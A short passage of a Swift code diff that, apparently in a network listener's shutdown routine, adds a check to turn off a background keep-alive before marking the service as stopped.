             self.sessions.removeAll()
             self.listener?.cancel()
             self.listener = nil
+            if self.keepAliveActive {
+                self.keepAliveActive = false
+                BackgroundKeepAlive.stop()
+            }
             DispatchQueue.main.async { self.isRunning = false }
         }
     }
